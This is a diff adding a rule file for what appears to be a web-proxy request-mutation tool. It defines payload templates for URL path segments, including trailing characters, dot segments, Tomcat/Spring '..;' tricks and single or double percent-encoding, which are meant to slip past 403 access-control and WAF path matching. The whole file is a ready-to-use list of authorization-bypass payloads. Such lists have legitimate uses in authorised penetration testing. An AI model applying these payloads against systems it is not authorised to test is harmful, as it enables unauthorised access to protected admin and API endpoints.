@@ -1,0 +1,27 @@
+# Mutator rule file — schema 1
+# target: selection   -> select text in a request, right-click > Mutator > Selection > path
+# Action: replace_selection, values = templates. Tokens:
+#   {sel}        the text you selected            {sel_upper} / {sel_lower}
+#   {sel_urlall} every byte %XX-encoded           {sel_dblurl} every byte %25XX-encoded
+# Best used on ONE path segment, e.g. select  admin  in  /api/admin/users
+# Quote every value. Add a trick once, it runs on every future click.
+
+target: selection
+rules:
+  - id: path-suffix
+    note: Trailing junk that routers strip but ACL/WAF path matchers do not.
+    tags: [403-bypass, acl]
+    action: replace_selection
+    values: ["{sel}/", "{sel}//", "{sel}/.", "{sel}%20", "{sel}%09", "{sel}%00", "{sel}?", "{sel}#", "{sel};", "{sel};.css", "{sel}.json", "{sel}..;/", "{sel}%2f", "{sel}~"]
+
+  - id: path-prefix
+    note: Dot segments and Tomcat/Spring ..; normalisation differences between proxy and backend.
+    tags: [403-bypass, parser-differential]
+    action: replace_selection
+    values: ["./{sel}", "%2e/{sel}", "..;/{sel}", ";/{sel}", "/{sel}", "%2f{sel}"]
+
+  - id: path-encoding
+    note: Matcher compares raw bytes, backend decodes (or decodes twice).
+    tags: [403-bypass, waf-bypass, parser-differential]
+    action: replace_selection
+    values: ["{sel_urlall}", "{sel_dblurl}", "{sel_upper}"]
